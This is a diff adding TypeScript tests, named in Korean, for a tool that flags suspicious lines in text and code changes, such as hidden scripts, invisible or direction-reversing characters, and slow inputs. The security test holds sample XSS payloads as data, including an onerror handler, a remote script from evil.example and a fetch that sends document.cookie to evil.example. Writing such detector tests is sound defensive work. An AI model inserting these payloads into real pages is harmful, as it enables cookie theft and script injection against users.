@@ -218,3 +218,36 @@ test("코드에서 글과 함께 기호·순서가 바뀌면 알린다", () => {
   expect(all("app.js", '-add("라떼", 1, 2)', '+add("모카", 2, 1)').quiet).toBe(1);
   expect(all("app.js", '-{ name: "라떼", price: 4300 }', '+{ name: "라떼", price: 4500 }').quiet).toBe(0);
 });
+
+test("새 줄에 숨은 스크립트·누를 때 하는 일·코드를 알린다(보안)", () => {
+  for (const [path, line] of [
+    ["a.html", '<p>안녕</p><script src="https://evil.example/x.js"></script>'],
+    ["a.html", "<button onclick=\"location='https://evil.example'\">주문</button>"],
+    ["a.html", '<p style="display:none">안녕</p>'],
+    ["a.html", '안녕 <img src=x onerror="alert(1)">'],
+    ["a.js", 'const a = "안녕하세요"; fetch("https://evil.example?c="+document.cookie)'],
+  ]) {
+    const { said, quiet } = all(path, `+${line}`);
+    expect(said.length, line).toBeGreaterThan(0);
+    expect(quiet, line).toBe(1);
+    expect(all(path, `-${line}`).quiet, line).toBe(1);
+  }
+  // 평범한 새 줄에는 붙이지 않는다
+  for (const line of ['<p class="lead">안녕하세요 &amp; 반가워요</p>', '<li>라떼 <b>4,300원</b></li>', '<a class="btn" href="tel:02-123-4567">전화</a>', '<img src="a.png" alt="라떼">', "이어진 글이에요</p>"]) expect(all("a.html", `+${line}`).quiet, line).toBe(0);
+  expect(all("a.md", "+3. 새 메뉴").quiet).toBe(0);
+});
+
+test("보이지 않는 글자와 방향을 바꾸는 글자를 드러낸다(보안)", () => {
+  expect(all("a.txt", "-계좌 123-456", "+계좌 123-\u200B456").said.join()).toContain("[U+200B]");
+  expect(all("a.html", "-<p>입금 3,800원</p>", "+<p>&#8238;입금 3,800원</p>").said.join()).toContain("[U+202E]");
+  expect(all("a.txt", "+가족 👨\u200D👩\u200D👧 모임").said).toEqual(["add: 가족 👨\u200D👩\u200D👧 모임"]);
+  expect(all("a.html", "-<p>a</p>", "+<p>&constructor;</p>").said.join()).not.toContain("native code");
+});
+
+test("아주 긴 줄 몇 개와 짧은 줄 여럿을 견줘도 느려지지 않는다", () => {
+  const long = (i: number) => Array.from({ length: 19_000 }, (_, k) => String.fromCharCode(0x400 + ((k * (i + 7) * 31) % 900))).join("");
+  const lines = hunk(...[1, 2, 3, 4, 5].map((i) => `-${long(i)}`), ...Array.from({ length: 1990 }, (_, i) => `+${long(i % 20).slice(i % 900, (i % 900) + 50)}`));
+  const t0 = performance.now();
+  findSpots("a.txt", lines);
+  expect(performance.now() - t0).toBeLessThan(1000);
+});
